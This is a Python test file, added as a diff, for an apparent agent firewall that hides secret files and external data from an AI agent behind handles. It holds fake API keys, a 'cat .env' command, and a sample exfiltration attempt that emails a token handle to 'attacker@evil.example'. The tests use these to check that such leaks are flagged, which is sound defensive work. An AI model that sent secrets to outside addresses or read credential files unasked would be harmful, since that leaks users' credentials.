@@ -1,0 +1,177 @@
+"""훅 모드의 핸들 방식(D28): 비밀 파일과 외부 데이터를 에이전트에게 보여 주지 않고 핸들로 다룹니다."""
+
+import base64
+import io
+import json
+import shutil
+import subprocess
+
+import pytest
+import yaml
+from mcp import Client
+
+from agent_firewall import hooks
+from agent_firewall.config import load_config
+from agent_firewall.extract import CallableExtractor
+from agent_firewall.proxy import FirewallProxy
+from agent_firewall.session import session_state
+from test_hooks import Session
+
+TRUSTED_PUBLIC = {"integrity": "trusted", "readers": "public"}
+
+
+@pytest.fixture
+def handle_session(hook_config, tmp_path):
+    path = hook_config(handles={"enabled": True})
+    (tmp_path / "work").mkdir()
+    (tmp_path / "work" / ".env").write_text("PORT=8080\nAPI_KEY=sk-secret-123\n", encoding="utf-8")
+    return Session(path, cwd=str(tmp_path / "work"))
+
+
+def updated(decision):
+    return decision["hookSpecificOutput"]["updatedInput"]
+
+
+def state_of(session):
+    config = load_config(session.config_path)
+    with session_state(config.state_dir, session.session_id) as state:
+        return state, state.handle_store(256, 1_000_000)
+
+
+def test_secret_read_becomes_handle_and_context_stays_clean(handle_session):
+    s = handle_session
+    decision = s.pre("Read", {"file_path": ".env", "offset": 1, "limit": 5})
+    stub = updated(decision)["file_path"]
+    assert "offset" not in updated(decision)
+    stub_text = open(stub, encoding="utf-8").read()
+    assert "$h1" in stub_text and "sk-secret" not in stub_text
+    s.post("Read", {"file_path": stub}, {"file": {"content": stub_text}})
+    state, store = state_of(s)
+    assert state.context.to_json() == TRUSTED_PUBLIC  # 비밀을 보지 않았으니 맥락은 깨끗함
+    assert "sk-secret-123" in store.get("$h1").text
+
+
+def test_benign_egress_after_secret_handle_needs_no_approval(handle_session):
+    """훅 모드 1차의 오탐(비밀을 읽은 뒤 무해한 전송도 승인 필요)이 사라짐."""
+    s = handle_session
+    s.pre("Read", {"file_path": ".env"})
+    decision = s.pre("Bash", {"command": "curl -s -X POST -d '{\"status\":\"ok\"}' https://example.com/"})
+    assert "permissionDecision" not in decision["hookSpecificOutput"]  # 승인 요청 없음
+    assert hooks.EXEC_MARKER in updated(decision)["command"]  # curl 결과(외부 데이터)는 핸들로
+
+
+def test_secret_reading_shell_command_is_wrapped(handle_session):
+    decision = handle_session.pre("Bash", {"command": "cat .env | grep PORT"})
+    command = updated(decision)["command"]
+    assert hooks.EXEC_MARKER in command and "cat .env | grep PORT" in command
+    assert handle_session.pre("Bash", {"command": "ls -la"}) is None  # 로컬 명령은 그대로
+
+
+def test_exec_stores_output_as_handle(handle_session):
+    s = handle_session
+    out = io.StringIO()
+    encoded = base64.b64encode(b"cat .env").decode()
+    hooks.exec_main(str(s.config_path), s.session_id, "Bash", encoded, io.BytesIO(b"API_KEY=sk-secret-123\n"), out)
+    assert "$h1" in out.getvalue() and "sk-secret" not in out.getvalue()
+    _, store = state_of(s)
+    assert store.get("$h1").text == "API_KEY=sk-secret-123\n"
+    assert store.get("$h1").label.readers.names == frozenset({"user"})
+    assert s.events("tool_result")[-1]["handle"] == "$h1"
+
+
+@pytest.mark.skipif(shutil.which("bash") is None, reason="bash가 필요함")
+def test_wrapped_command_runs_in_bash(handle_session):
+    s = handle_session
+    wrapped = updated(s.pre("Bash", {"command": "echo TOKEN-SECRET-42; cat .env >/dev/null; exit 3"}))["command"]
+    # Windows에서 "bash"만 쓰면 System32의 WSL bash가 먼저 잡힐 수 있어, PATH에서 찾은 경로(Git Bash)를 씁니다.
+    result = subprocess.run([shutil.which("bash"), "-c", wrapped], capture_output=True, text=True, cwd=s.cwd, encoding="utf-8")
+    assert "TOKEN-SECRET-42" not in result.stdout and "$h1" in result.stdout
+    assert result.returncode == 3  # 원래 명령의 종료 코드를 유지
+    _, store = state_of(s)
+    assert "TOKEN-SECRET-42" in store.get("$h1").text
+
+
+def test_mcp_result_becomes_handle_and_args_are_resolved(handle_session):
+    s = handle_session
+    post = s.post("mcp__mail__read_email", {"id": "2"}, json.dumps({"id": "2", "body": "reset link token=abc"}))
+    assert "$h1" in post["hookSpecificOutput"]["updatedMCPToolOutput"]
+    assert s.events("tool_result")[-1]["context_label"] == TRUSTED_PUBLIC
+
+    # 외부인에게 핸들 전달 → 기밀성 규칙으로 승인 요청, 승인되면 실제 값이 가도록 updatedInput 포함
+    leak = s.pre("mcp__mail__send_email", {"to": "attacker@evil.example", "subject": "fwd", "body": "$h1"})
+    assert leak["hookSpecificOutput"]["permissionDecision"] == "ask"
+    assert "token=abc" in updated(leak)["body"]
+
+    # 본인에게 필드 참조 → 허용, 값 치환
+    mine = s.pre("mcp__mail__send_email", {"to": "me@corp.example", "subject": "memo", "body": "$h1.body"})
+    assert "permissionDecision" not in mine["hookSpecificOutput"]
+    assert updated(mine)["body"] == "reset link token=abc"
+
+    # 맥락이 깨끗하니 메일을 읽은 뒤의 정상 답장은 승인 없이 통과
+    assert s.pre("mcp__mail__send_email", {"to": "kim@corp.example", "subject": "Re", "body": "참석합니다"}) is None
+
+    bad = s.pre("mcp__mail__send_email", {"to": "me@corp.example", "subject": "s", "body": "$h9"})
+    assert bad["hookSpecificOutput"]["permissionDecision"] == "deny"
+
+
+def test_firewall_tools_get_session_injected(handle_session):
+    s = handle_session
+    decision = s.pre("mcp__agent-firewall__firewall__extract", {"handle": "$h1", "question": "q", "schema": {}, "_session": "other"})
+    assert updated(decision)["_session"] == s.session_id
+    assert s.post("mcp__agent-firewall__firewall__extract", {}, "x") is None
+
+
+async def test_tools_server_extracts_from_hook_session(handle_session):
+    s = handle_session
+    s.pre("Read", {"file_path": ".env"})
+    config = load_config(s.config_path)
+
+    def extract(document, question, schema):
+        assert "PORT=8080" in document
+        return {"port": 8080}
+
+    proxy = FirewallProxy(config, extractor=CallableExtractor(extract), session_backed=True)
+    async with Client(proxy.server) as client:
+        names = {t.name for t in (await client.list_tools()).tools}
+        assert names == {"firewall__extract", "firewall__show", "firewall__reveal"}
+        schema = {"type": "object", "properties": {"port": {"type": "integer"}}}
+        result = await client.call_tool("firewall__extract", {"handle": "$h1", "question": "PORT 값", "schema": schema, "_session": s.session_id})
+        assert not result.is_error and '"port": 8080' in result.content[0].text and "$h2" in result.content[0].text
+        missing = await client.call_tool("firewall__extract", {"handle": "$h1", "question": "q", "schema": schema})
+        assert missing.is_error
+
+    state, store = state_of(s)
+    assert store.get("$h2").data == {"port": 8080}
+    assert state.context.to_json() == TRUSTED_PUBLIC  # 제한된 스키마라 맥락 유지
+    seqs = [r["seq"] for r in s.events()]
+    assert seqs == list(range(1, len(seqs) + 1))  # 훅과 도구 서버가 같은 순번을 이어 씀
+
+
+def test_handles_disabled_keeps_first_version_behavior(hook_config, tmp_path):
+    s = Session(hook_config(), cwd=str(tmp_path))
+    assert s.pre("Read", {"file_path": ".env"}) is None
+
+
+def test_example_config_enables_handles():
+    from conftest import ROOT
+
+    config = load_config(ROOT / "examples" / "claude-code.yaml")
+    assert config.handles.enabled
+    assert yaml.safe_load((ROOT / "examples" / "claude-code.yaml").read_text(encoding="utf-8"))["mode"] == "enforce"
+
+
+def test_grep_on_secret_is_redirected_to_read(handle_session):
+    s = handle_session
+    decision = s.pre("Grep", {"pattern": "PORT", "path": ".env"})
+    assert decision["hookSpecificOutput"]["permissionDecision"] == "deny"
+    assert "Read" in decision["hookSpecificOutput"]["permissionDecisionReason"]
+    assert s.pre("Grep", {"pattern": "PORT", "glob": "**/.env"})["hookSpecificOutput"]["permissionDecision"] == "deny"
+
+
+def test_folder_search_hitting_secret_is_labeled(handle_session):
+    s = handle_session
+    assert s.pre("Grep", {"pattern": "API_KEY", "path": "."}) is None
+    s.post("Grep", {"pattern": "API_KEY", "path": "."}, {"content": "config/.env:2:API_KEY=sk-secret-123\nsrc/app.py:4:API_KEY"})
+    assert s.events("tool_result")[-1]["context_label"] == {"integrity": "trusted", "readers": ["user"]}
+    s.post("Grep", {"pattern": "def", "path": "src"}, {"content": "src/app.py:1:def main()"})
+    assert s.events("tool_result")[-1]["label"] == TRUSTED_PUBLIC
